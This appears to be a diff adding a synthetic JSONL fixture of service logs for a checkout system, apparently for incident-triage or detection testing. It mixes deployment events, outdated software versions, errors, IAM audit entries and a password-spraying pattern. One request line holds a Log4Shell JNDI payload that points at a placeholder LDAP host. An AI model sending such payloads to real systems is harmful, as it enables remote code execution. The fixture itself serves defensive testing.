@@ -1,0 +1,23 @@
+{"timestamp":"2026-11-10T19:55:00Z","type":"deploy","service":"checkout","severity":"info","message":"Release 2026.11.10 rolled out to checkout"}
+{"timestamp":"2026-11-10T19:58:00Z","type":"log","service":"checkout","severity":"info","message":"Starting Node.js v14.17.0 on host web-1 region us-east-1"}
+{"timestamp":"2026-11-10T19:58:10Z","type":"log","service":"edge","severity":"info","message":"nginx/1.18.0 worker process started"}
+{"timestamp":"2026-11-10T19:58:20Z","type":"log","service":"db","severity":"info","message":"PostgreSQL 12.4 on x86_64-pc-linux-gnu ready to accept connections"}
+{"timestamp":"2026-11-10T19:58:30Z","type":"log","service":"api","severity":"info","message":"log4j-core 2.14.1 initialised, org.apache.logging.log4j.core.LoggerContext started"}
+{"timestamp":"2026-11-10T20:00:00Z","type":"error","service":"checkout","severity":"error","message":"upstream timed out (110: Connection timed out) while reading response from upstream"}
+{"timestamp":"2026-11-10T20:00:05Z","type":"error","service":"checkout","severity":"error","message":"org.postgresql.util.PSQLException: FATAL: remaining connection slots are reserved"}
+{"timestamp":"2026-11-10T20:00:30Z","type":"error","service":"checkout","severity":"error","message":"Pod checkout-7d9 OOMKilled, then CrashLoopBackOff"}
+{"timestamp":"2026-11-10T20:01:00Z","type":"alert","service":"checkout","severity":"critical","message":"error rate above 20 percent for checkout"}
+{"timestamp":"2026-11-10T20:02:00Z","type":"audit","service":"iam","severity":"info","message":"CreateAccessKey by arn:aws:iam::123456789012:user/build region us-east-1"}
+{"timestamp":"2026-11-10T20:02:10Z","type":"audit","service":"iam","severity":"info","message":"ConsoleLogin MFAUsed No for arn:aws:iam::123456789012:user/ops"}
+{"timestamp":"2026-11-10T20:03:00Z","type":"request","service":"edge","severity":"warn","message":"GET /search?q=${jndi:ldap://203.0.113.9/a} 200","user":"alice","country":"IN"}
+{"timestamp":"2026-11-10T20:03:30Z","type":"request","service":"edge","severity":"warn","message":"GET /login ok","user":"alice","country":"US"}
+{"timestamp":"2026-11-10T20:04:00Z","type":"auth","service":"auth","severity":"warn","message":"failed login for bob","src_ip":"198.51.100.7","user":"bob"}
+{"timestamp":"2026-11-10T20:04:10Z","type":"auth","service":"auth","severity":"warn","message":"failed login for carol","src_ip":"198.51.100.7","user":"carol"}
+{"timestamp":"2026-11-10T20:04:20Z","type":"auth","service":"auth","severity":"warn","message":"failed login for dave","src_ip":"198.51.100.7","user":"dave"}
+{"timestamp":"2026-11-10T20:04:30Z","type":"auth","service":"auth","severity":"warn","message":"failed login for erin","src_ip":"198.51.100.7","user":"erin"}
+{"timestamp":"2026-11-10T20:04:40Z","type":"auth","service":"auth","severity":"warn","message":"failed login for frank","src_ip":"198.51.100.7","user":"frank"}
+{"timestamp":"2026-11-10T20:04:50Z","type":"auth","service":"auth","severity":"warn","message":"failed login for gina","src_ip":"198.51.100.7","user":"gina"}
+{"timestamp":"2026-11-10T20:05:00Z","type":"auth","service":"auth","severity":"warn","message":"failed login for hank","src_ip":"198.51.100.7","user":"hank"}
+{"timestamp":"2026-11-10T20:05:10Z","type":"auth","service":"auth","severity":"warn","message":"failed login for ivy","src_ip":"198.51.100.7","user":"ivy"}
+{"timestamp":"2026-11-10T20:05:20Z","type":"auth","service":"auth","severity":"warn","message":"failed login for jack","src_ip":"198.51.100.7","user":"jack"}
+{"timestamp":"2026-11-10T20:05:30Z","type":"auth","service":"auth","severity":"warn","message":"failed login for kate","src_ip":"198.51.100.7","user":"kate"}
